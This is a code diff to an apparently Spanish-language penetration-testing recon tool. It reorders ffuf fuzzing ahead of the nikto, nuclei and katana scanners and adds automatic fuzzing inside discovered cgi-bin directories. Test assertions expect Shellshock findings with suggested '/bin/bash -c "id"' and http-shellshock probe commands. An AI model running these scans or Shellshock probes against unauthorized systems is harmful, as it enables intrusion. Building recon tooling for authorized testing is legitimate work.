+    # CGI: directorios, scripts (.sh primero), hallazgos con comandos reales y 'bash -c' para el id.
+    _lv_hits = [{"path": "index.html", "status": 200, "length": 10},
+                {"path": "cgi-bin/", "status": 403, "length": 9},
+                {"path": "cgi-bin/test.cgi", "status": 200, "length": 5},
+                {"path": "cgi-bin/user.sh", "status": 200, "length": 35},
+                {"path": "cgi-bin/x", "status": 404, "length": 1},
+                {"path": "bug/", "status": 200, "length": 3}]
+    assert _cgi_dirs_from_hits(_lv_hits) == ["cgi-bin/"]
+    assert _cgi_dirs_from_hits([{"path": "a/cgi-bin", "status": 301, "length": 0}]) == ["a/cgi-bin/"]
+    assert _cgi_dirs_from_hits([{"path": "cgi-bin/", "status": 200, "length": 0, "catchall": True}]) == []
+    _lv_sc = _cgi_scripts_from_hits(_lv_hits)
+    assert [h["path"] for h in _lv_sc] == ["cgi-bin/user.sh", "cgi-bin/test.cgi"]    # .sh primero; 404 y dirs fuera
+    _lv_f = _cgi_findings("10.0.0.5", 80, "http", "10.0.0.5", _lv_sc)
+    assert _lv_f[0][0] == "alta" and "Shellshock" in _lv_f[0][1] and "user.sh" in _lv_f[0][1]
+    assert _lv_f[1][0] == "media"                                                    # .cgi no asume bash
+    assert any('/bin/bash -c "id"' in c for c in _lv_f[0][2]) and any("http-shellshock" in c for c in _lv_f[0][2])
+    assert all("http://10.0.0.5:80/cgi-bin/user.sh" in c or "uri=/cgi-bin/user.sh" in c for c in _lv_f[0][2])
+    # _cgi_wordlist: escribe user/test + las de la lista base; sin duplicados.
+    with tempfile.TemporaryDirectory() as _lv_d:
+        _lv_base = Path(_lv_d) / "base.txt"
+        _lv_base.write_text("# c\nuser\nextra\n")
+        _lv_wl = _cgi_wordlist(_lv_d, str(_lv_base))
+        _lv_w = Path(_lv_wl).read_text().split()
+        assert "extra" in _lv_w and _lv_w.count("user") == 1 and "#" not in "".join(_lv_w)
+    # _seed_urls: directorios/rutas con pinta interesante → URLs extra para nuclei/katana (no ficheros sueltos,
+    # no ruido), el CGI primero y respetando el tope.
+    _lv_seed = _seed_urls("http", "10.0.0.5", 80,
+                          [{"path": "index.html", "status": 200, "length": 10},
+                           {"path": "bug", "status": 301, "length": 0, "redir": "http://10.0.0.5:80/bug/"},
+                           {"path": "cgi-bin/", "status": 403, "length": 9},
+                           {"path": "x/", "status": 500, "length": 9}])
+    assert _lv_seed[0] == "http://10.0.0.5:80/cgi-bin/" and "http://10.0.0.5:80/bug/" in _lv_seed
+    assert not any(u.endswith("index.html") or u.endswith("x/") for u in _lv_seed)
+    assert len(_seed_urls("http", "h", 80, [{"path": f"d{i}/", "status": 200, "length": 1} for i in range(40)], cap=5)) == 5
+
     # fp_msrpc: si rpcdump.py revela MS-RPRN/MS-PAR (spooler expuesto), ahora es un hallazgo
     # 'alta' (antes quedaba enterrado en el output crudo + sugerencia genérica de grep) y el
     # next-step pasa de "¿lo tiene?" a "ya sabemos que sí, coacciona autenticación". nxc_bin
@@ -31069,23 +31479,15 @@ def run_one(ip, name, args, folder=None):
         _write_report(preliminary=True)
         chown_results(base)   # bajo sudo: que puedas abrir el HTML preliminar ya mismo
 
-    # Fase 5e — escáneres web LENTOS y opt-in (nikto/nuclei/cms-scan/crawl): se lanzan
-    # aparte y DESPUÉS del informe preliminar de arriba, justo para no bloquearlo con
-    # algo que puede tardar varios minutos por puerto (nikto sobre todo). No hacen
-    # nada si ninguno de los 4 flags está encendido (el caso normal).
-    if will_slow_web:
-        phase("Fase 5e — escáneres web opt-in (nikto/nuclei/cms-scan/crawl, pueden tardar varios minutos)")
-        try:
-            footprint_web_slow(ip, webs_fp, footprints, whatweb_cache, host, args.aggressive, hostname=extra_dom)
-            render_footprint([f for f in footprints if f["proto"] == "web"])
-        except Exception as e:
-            _phase_fail("escáneres web (nikto/nuclei/cms/crawl)", e, base)
-        if not args.no_html:
-            _write_report(preliminary=True)   # 2º refresco: ya con nikto/nuclei/cms-scan/crawl
-            chown_results(base)
-
+    # ORDEN (descubrimiento antes que escaneo): Fase 6 (ffuf, dirs) → Fase 5e (nikto/nuclei/cms-scan/
+    # katana, SEMBRADOS con lo que ffuf descubrió) → Fase 7/7b (vhosts). Antes iban los escáneres
+    # primero, pero solo veían '/': lo que vive en un directorio no enlazado (el /cgi-bin/ de Shocker)
+    # quedaba fuera de nuclei/katana. Con el fuzzing EN VIVO en report.html ya no hay que esperar para
+    # verlo, y un Ctrl-C durante ffuf corta SOLO el fuzzing (conserva lo hallado) y el run sigue.
     try:
-        if not args.no_fuzz and webs and shutil.which("ffuf"):
+        _fuzz_on = bool(not args.no_fuzz and webs and shutil.which("ffuf"))
+        wls, ext = [], None
+        if _fuzz_on:
             wls = pick_wordlists(args.wordlist, args.profile, add_always=not args.no_big_wordlist)
             if _target_is_windows(services, host):
                 lc = _lowercase_wordlists(wls)
@@ -31100,35 +31502,102 @@ def run_one(ip, name, args, folder=None):
                 # Un puerto web = una tarea. El lock protege web_hits + el refresco del
                 # informe en vivo cuando varios puertos se fuzzean a la vez (ver abajo).
                 fuzz_lock = threading.Lock()
+                _FUZZ_STOP.clear()           # un Ctrl-C de un objetivo anterior no debe cortar este
                 # Hallazgos de ffuf → el footprint 'web' de CADA puerto (mismo lookup que ya usa
                 # footprint_web_slow para katana/nikto/nuclei), para que entren en Quick Wins/
                 # Hallazgos accionables igual que cualquier otro hallazgo — antes ffuf solo
                 # rellenaba la tabla pasiva de 'Fuzzing web/vhosts', invisible ahí.
                 by_port_web = {fpr["ports"][0]: fpr for fpr in footprints if fpr["proto"] == "web"}
+                port_live = {}               # puerto → _FuzzLive: estado EN VIVO del fuzzing de ese puerto
+
+                def _publish_port(p, live):
+                    """(con fuzz_lock tomado) Vuelca el estado en vivo de un puerto a web_hits + los
+                    hallazgos 'ffuf N:' del footprint web + el informe. Idempotente ante --resume: el
+                    footprint 'web' se recarga de findings.json CON sus hallazgos ffuf de la pasada
+                    anterior; sin quitar los previos de ESTE puerto, el MISMO 'ffuf 80: N ruta(s)…'
+                    salía duplicado 2-3× (H3) — y ahora además se republica en cada refresco en vivo."""
+                    hits_now = live.snapshot()
+                    web_hits[p["port"]] = hits_now
+                    wfpr = by_port_web.get(p["port"])
+                    if wfpr is not None:
+                        _ffp = f"ffuf {p['port']}:"
+                        wfpr["findings"] = [fnd for fnd in wfpr["findings"] if not str(fnd[1]).startswith(_ffp)]
+                        wfpr["findings"].extend(_ffuf_hit_findings(p["port"], hits_now))
+                    _write_report(preliminary=True, quiet=True)   # informe en vivo: crece mientras ffuf corre
+                    return hits_now
+
+                def _mk_on_hit(p, live, tag):
+                    """Callback de ffuf EN VIVO para UN puerto: acumula el hit y, como mucho cada
+                    FFUF_LIVE_REFRESH_S s, refresca report.html y suelta UNA línea de progreso."""
+                    def _on_hit(h):
+                        with fuzz_lock:
+                            if live.add(h) and live.due():
+                                new = live.take_new()
+                                _publish_port(p, live)
+                                info(f"{tag} — ffuf en vivo: +{len(new)} nueva(s) ({_live_sample(new)}) · "
+                                     f"{len(live.hits)} en total → report.html actualizado")
+                    return _on_hit
+
+                def _cgi_followup(p, live, tag):
+                    """RETROALIMENTACIÓN: si el fuzzing raíz descubrió un directorio CGI (cgi-bin/…),
+                    fuzzear DENTRO con extensiones de script — ffuf no recursa en un 403 sin redirect y
+                    .sh no está en la lista normal, así que sin esto user.sh (Shocker) no aparece JAMÁS —
+                    y convertir los scripts hallados en hallazgo + comandos concretos (sin autoexplotar).
+                    En --stealth solo la lista corta propia (el common.txt completo tardaría una eternidad
+                    con ese ritmo)."""
+                    if _FUZZ_STOP.is_set():
+                        return
+                    cdirs = _cgi_dirs_from_hits(live.snapshot())
+                    if not cdirs:
+                        return
+                    cwl = _cgi_wordlist(webdir, None if args.stealth else WORDLIST_FALLBACK)
+                    if not cwl:
+                        return
+                    cext = _CGI_EXT_WINDOWS if _target_is_windows(services, host) else _CGI_EXT_LINUX
+                    for d in cdirs:
+                        info(f"{tag} — directorio CGI descubierto (/{d}) → fuzz DENTRO con {cext} "
+                             "(ffuf no recursa en un 403 y .sh no está en la lista normal)")
+                        chits = fuzz_dirs(ip, p, [cwl], cext, webdir, stealth=args.stealth, proxy=args.proxy,
+                                          hostname=extra_dom, on_hit=_mk_on_hit(p, live, tag),
+                                          subpath=d, recursion=False)
+                        with fuzz_lock:
+                            live.merge(chits)
+                    scripts = _cgi_scripts_from_hits(live.snapshot())
+                    with fuzz_lock:
+                        wfpr = by_port_web.get(p["port"])
+                        if wfpr is not None:
+                            _cp = f"CGI {p['port']}:"          # idempotente ante --resume (como 'ffuf N:')
+                            wfpr["findings"] = [fnd for fnd in wfpr["findings"] if not str(fnd[1]).startswith(_cp)]
+                            for _sev, _txt, _cmds in _cgi_findings(ip, p["port"], web_scheme(p),
+                                                                   extra_dom or ip, scripts):
+                                wfpr["findings"].append((_sev, _txt))
+                                _attach_cmd(wfpr, _txt, _cmds)
+                        for _h in scripts[:8]:
+                            good(f"{tag} — script CGI: /{_h['path']} ({_h['status']})")
 
                 def _fuzz_one_port(p):
                     e = ext if ext is not None else guess_extensions(p, whatweb_cache.get(p["port"], ""))
                     tag = f"{web_scheme(p)}://{ip}:{p['port']}"
-                    hits = fuzz_dirs(ip, p, wls, e, webdir, stealth=args.stealth, proxy=args.proxy,
-                                      hostname=extra_dom)
-                    with fuzz_lock:                      # salida + web_hits + informe, atómico por puerto
-                        web_hits[p["port"]] = hits
-                        wfpr = by_port_web.get(p["port"])
-                        if wfpr is not None:
-                            # Idempotente ante --resume: el footprint 'web' se recarga de
-                            # findings.json CON sus hallazgos ffuf de la pasada anterior; sin esto,
-                            # cada pasada re-extendía y el MISMO 'ffuf 80: N ruta(s)…' salía
-                            # duplicado 2-3× (H3). Se quitan los ffuf previos de ESTE puerto y se
-                            # reponen con los frescos.
-                            _ffp = f"ffuf {p['port']}:"
-                            wfpr["findings"] = [fnd for fnd in wfpr["findings"]
-                                                if not str(fnd[1]).startswith(_ffp)]
-                            wfpr["findings"].extend(_ffuf_hit_findings(p["port"], hits))
-                        _write_report(preliminary=True, quiet=True)   # informe en vivo: crece con cada puerto
-                        info(f"{tag} — {sanitize(version_str(p)) or p['name'] or '?'}  (-e {e})")
-                        if hits:
-                            good(f"{tag} — {len(hits)} rutas:")
-                            for h in sorted(hits, key=lambda x: -(x["length"] or 0))[:40]:
+                    live = _FuzzLive()
+                    with fuzz_lock:
+                        port_live[p["port"]] = live
+                        info(f"{tag} — {sanitize(version_str(p)) or p['name'] or '?'}  (-e {e}) · fuzzeando; "
+                             f"lo que aparezca va entrando en report.html en vivo")
+                    try:
+                        hits = fuzz_dirs(ip, p, wls, e, webdir, stealth=args.stealth, proxy=args.proxy,
+                                         hostname=extra_dom, on_hit=_mk_on_hit(p, live, tag))
+                        with fuzz_lock:
+                            live.merge(hits)     # lista AUTORITATIVA (-o de ffuf / caché de --resume)
+                        _cgi_followup(p, live, tag)
+                    except KeyboardInterrupt:
+                        with fuzz_lock:          # lo encontrado hasta ahora NO se pierde
+                            _publish_port(p, live)
+                        raise
+                    with fuzz_lock:              # salida + web_hits + informe, atómico por puerto
+                        final = _publish_port(p, live)
+                        if final:
+                            good(f"{tag} — {len(final)} rutas:")
+                            for h in sorted(final, key=lambda x: -(x["length"] or 0))[:40]:
                                 print(f"    {C_GREEN}{h['status']}{C_RESET} /{h['path']}  ({h['length']} b)")
                         else:
                             info(f"{tag} — sin resultados.")
@@ -31138,15 +31607,63 @@ def run_one(ip, name, args, folder=None):
                 # (su gracia es ir despacio y de uno en uno), con 1 solo puerto tampoco, y bajo
                 # --tunnel TAMPOCO: N puertos × hilos de ffuf a la vez sobre-suscriben el pivot y
                 # devuelven resultados parciales (#7) — mejor secuencial (run_ffuf ya baja hilos).
-                if args.stealth or TUNNEL or len(webs_fuzz) <= 1:
-                    for p in webs_fuzz:
-                        _fuzz_one_port(p)
-                else:
-                    info(f"Fuzzeo {len(webs_fuzz)} puertos web en paralelo (--stealth los haría de uno en uno)")
-                    with concurrent.futures.ThreadPoolExecutor(max_workers=min(len(webs_fuzz), 4)) as _wex:
-                        list(_wex.map(_fuzz_one_port, webs_fuzz))
+                try:
+                    if args.stealth or TUNNEL or len(webs_fuzz) <= 1:
+                        for p in webs_fuzz:
+                            _fuzz_one_port(p)
+                    else:
+                        info(f"Fuzzeo {len(webs_fuzz)} puertos web en paralelo (--stealth los haría de uno en uno)")
+                        with concurrent.futures.ThreadPoolExecutor(max_workers=min(len(webs_fuzz), 4)) as _wex:
+                            try:
+                                list(_wex.map(_fuzz_one_port, webs_fuzz))
+                            except KeyboardInterrupt:
+                                _FUZZ_STOP.set()   # ANTES de que el 'with' espere a los hilos: que no abran listas nuevas
+                                raise
+                except KeyboardInterrupt:
+                    # Ctrl-C durante el fuzzing de directorios: se corta SOLO ese fuzzing (ffuf ya recibió el
+                    # mismo SIGINT del terminal y escribió lo suyo), se CONSERVA lo encontrado (ya está en
+                    # web_hits/informe vía el stream en vivo) y el run sigue con las demás fases.
+                    # Un segundo Ctrl-C ya aborta todo el run, como siempre.
+                    _FUZZ_STOP.set()
+                    warn("Ctrl-C: corto el fuzzing de directorios y CONSERVO lo encontrado hasta ahora; sigo "
+                         "con las demás fases (Ctrl-C otra vez = abortar el run entero).")
+                    with fuzz_lock:
+                        for _pp in webs_fuzz:
+                            _lv = port_live.get(_pp["port"])
+                            if _lv is not None:
+                                _publish_port(_pp, _lv)
             else:
                 warn("No hay wordlist de directorios (instala seclists o pasa -w).")
+
+        # Fase 5e — escáneres web LENTOS y opt-in (nikto/nuclei/cms-scan/crawl): ahora DESPUÉS del
+        # fuzzing (descubrimiento primero) y SEMBRADOS con los directorios/rutas que ffuf encontró:
+        # nuclei y katana los reciben como objetivos extra (nikto sigue en la raíz). Se lanzan aparte
+        # del informe preliminar, justo para no bloquearlo con algo que puede tardar varios minutos
+        # por puerto (nikto sobre todo). No hacen nada si ninguno de los 4 flags está encendido.
+        if will_slow_web:
+            phase("Fase 5e — escáneres web opt-in (nikto/nuclei/cms-scan/crawl, tras el fuzzing y sembrados con lo "
+                  "que ffuf descubrió; pueden tardar varios minutos)")
+            _seeds = {}
+            for _sp in webs_fp:
+                _sh = web_hits.get(_sp["port"])
+                if _sh:
+                    _su = _seed_urls(web_scheme(_sp), extra_dom or ip, _sp["port"], _sh)
+                    if _su:
+                        _seeds[_sp["port"]] = _su
+            if _seeds:
+                info("nuclei/katana sembrados con lo que descubrió ffuf: " +
+                     ", ".join(f":{k} +{len(v)} URL(s)" for k, v in _seeds.items()))
+            try:
+                footprint_web_slow(ip, webs_fp, footprints, whatweb_cache, host, args.aggressive,
+                                   hostname=extra_dom, seeds_by_port=_seeds)
+                render_footprint([f for f in footprints if f["proto"] == "web"])
+            except Exception as e:
+                _phase_fail("escáneres web (nikto/nuclei/cms/crawl)", e, base)
+            if not args.no_html:
+                _write_report(preliminary=True)   # refresco: ya con nikto/nuclei/cms-scan/crawl
+                chown_results(base)
+
+        if _fuzz_on:
 
             # Fase 7 — vhost: dominio de --vhost/hostname, o el base autodescubierto.
             # Si ya nos dieron --vhost-names, los vhosts ya están en `vhosts` (arriba) y
@@ -31553,7 +32070,7 @@ def main():
                          "están tasados y el resto de subdominios (p. ej. '*.dominio.com') está fuera de "
                          "scope explícitamente.")
     g_lentas.add_argument("--nikto", action="store_true",
-                    help="Lanza nikto DE VERDAD contra cada servicio web (Fase 5), no solo lo sugiere. "
+                    help="Lanza nikto DE VERDAD contra cada servicio web (Fase 5e, tras el fuzzing), no solo lo sugiere. "
                          "OFF por defecto: es un escaneo completo de vulnerabilidades/config conocidas, "
                          "lento (varios minutos por servicio web) y ruidoso — opt-in a propósito.")
     g_lentas.add_argument("--cms-scan", action="store_true",
@@ -31564,11 +32081,13 @@ def main():
     g_lentas.add_argument("--crawl", action="store_true",
                     help="Crawling real con katana contra cada servicio web: sigue enlaces/JS/formularios "
                          "DE VERDAD (no adivina rutas como el diccionario de ffuf). Acotado (profundidad 2, "
-                         "máx. 60 páginas) para no dispararse. OFF por defecto — opt-in.")
+                         "máx. 60 páginas) para no dispararse. Corre DESPUÉS del fuzzing y se siembra con "
+                         "los directorios que ffuf descubrió (p. ej. /cgi-bin/). OFF por defecto — opt-in.")
     g_lentas.add_argument("--nuclei", action="store_true",
                     help="Lanza nuclei (ProjectDiscovery) contra cada servicio web: plantillas de la "
                          "comunidad para CVEs conocidos, exposiciones y malas configuraciones. Filtra la "
                          "salida a severidad low+ (descarta el ruido 'info' de detección de tecnología). "
+                         "Corre DESPUÉS del fuzzing y se siembra con los directorios que ffuf descubrió. "
                          "OFF por defecto: escaneo completo de plantillas, lento y ruidoso — opt-in.")
     g_informe.add_argument("--no-html", action="store_true", help="No generar report.html / findings.json.")
     g_informe.add_argument("-v", "--verbose", action="store_true",
